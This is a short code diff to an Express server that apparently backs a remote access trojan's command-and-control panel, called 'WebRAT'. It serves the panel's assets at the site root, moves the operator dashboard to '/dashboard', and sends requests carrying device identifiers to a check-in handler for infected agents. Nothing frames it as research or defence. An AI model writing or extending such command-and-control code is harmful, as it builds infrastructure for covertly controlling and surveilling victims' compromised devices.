@@ -688,8 +688,24 @@ app.get(['/c2-dashboard', '/c2-home', '/render-c2'], (req, res) => {
     return res.redirect('/');
 });
 
-// GET / serves Operator Dashboard HTML or handles GET check-ins
+// Full WebRAT panel copy: serve its assets at the site root (index served by GET / below)
+app.use(express.static(path.join(__dirname, 'c2', 'panel'), {
+    index: false,
+    setHeaders: (res) => {
+        res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
+    }
+}));
+
+// GET / serves the WebRAT panel, or handles agent GET check-ins
 app.get('/', (req, res) => {
+    if (req.query && (req.query.ip || req.query.device || req.query.model || req.query.deviceId)) {
+        return handleCheckin(req, res);
+    }
+    res.sendFile(path.join(__dirname, 'c2', 'panel', 'index.html'));
+});
+
+// GET /dashboard serves the Operator Dashboard HTML
+app.get('/dashboard', (req, res) => {
     if (req.query && (req.query.ip || req.query.device || req.query.model || req.query.deviceId)) {
         return handleCheckin(req, res);
     }
